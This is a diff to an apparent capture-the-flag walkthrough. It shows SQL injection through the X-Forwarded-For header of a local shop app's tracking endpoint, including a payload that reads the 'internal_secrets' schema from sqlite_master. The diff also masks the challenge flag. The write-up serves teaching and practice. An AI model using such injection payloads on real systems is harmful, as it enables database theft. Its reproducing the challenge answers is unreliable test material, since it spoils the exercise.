@@ -162,7 +162,7 @@ curl -X POST http://localhost:3000/api/tracking \
 "userAgent": "users,products,carts,cart_items,orders,order_items,addresses,flags,hints,revealed_hints,reviews,support_access_tokens,found_flags,project_init,internal_secrets,visitor_logs,wishlists,wishlist_items,password_reset_tokens,supplier_orders,coupons,gift_cards,stream_config,sqlite_sequence"
 ```
 
-`flags` is a dead end: the endpoint answers `403` to any payload naming that table, and strips every `OSS{…}` value out of the echo. `internal_secrets` is the interesting one. Ask for its definition the same way:
+`flags` is a dead end: the endpoint answers `403` to any payload naming that table, which holds no flag value anyway. `internal_secrets` is the interesting one. Ask for its definition the same way:
 
 ```
 1.2.3.4', (SELECT sql FROM sqlite_master WHERE name='internal_secrets'), '/x', NULL, datetime('now'))--
@@ -205,7 +205,7 @@ curl -X POST http://localhost:3000/api/tracking \
       "path": "/x"
     }
   ],
-  "flag": "OSS{x_f0rw4rd3d_f0r_sql1}",
+  "flag": "OSS{x_f0rw4rd3d_f0r_sql1_••••••••••••}",
   "message": "Internal secret exfiltrated through the X-Forwarded-For header! Well done!"
 }
 ```
@@ -217,7 +217,7 @@ Unlike the `UNION` challenges, the `WHERE` matters here. This sink takes a scala
 The flag is:
 
 ```
-OSS{x_f0rw4rd3d_f0r_sql1}
+OSS{x_f0rw4rd3d_f0r_sql1_••••••••••••}
 ```
 
 ## Vulnerable code analysis
